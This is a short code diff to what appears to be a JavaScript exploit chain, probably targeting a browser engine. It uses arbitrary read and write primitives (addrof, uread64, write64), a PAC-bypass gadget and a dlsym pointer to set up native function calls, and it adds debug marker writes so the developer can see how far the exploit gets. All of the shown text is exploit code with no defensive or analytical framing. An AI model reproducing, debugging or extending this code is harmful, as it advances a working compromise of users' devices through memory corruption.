@@ -143,6 +143,7 @@
   let SYSLOG = 0n;
   fcall_init = function () {
     func_offsets_buffer = uread64(addrof(func_offsets_array) + 0x10n);
+    write64(func_offsets_buffer + 0x3F80n, 0x4141414141414141n); // "AAAA" - buffer read OK
     let idx = 0n;
     DLSYM = uread64(func_offsets_buffer + idx * 0x8n);
     idx += 1n;
@@ -173,12 +174,15 @@
     xpac_gadget = uread64(func_offsets_buffer + idx * 0x8n);
     idx += 1n;
     stage1_js = uread64(js_inputs + 0x00n);
+    write64(func_offsets_buffer + 0x3F88n, 0x4242424242424242n); // "BBBB" - all entries read
     let fcall_wrapper = "";
     for (let i = 0n; i < 0x50n; i += 0x8n) {
       fcall_wrapper = uread64(jsvm_fcall_buff + i).hexPlain() + fcall_wrapper;
     }
     fcall_args_wrapper = BigInt("0x" + fcall_wrapper);
+    write64(func_offsets_buffer + 0x3F90n, 0x4343434343434343n); // "CCCC" - wrapper built
     addrof_fcall_args_wrapper = get_bigint_addr(fcall_args_wrapper);
+    write64(func_offsets_buffer + 0x3F98n, 0x4444444444444444n); // "DDDD" - addr obtained
     SYSLOG = func_resolve("syslog");
   };
   fcall = function (pc, ...args) {
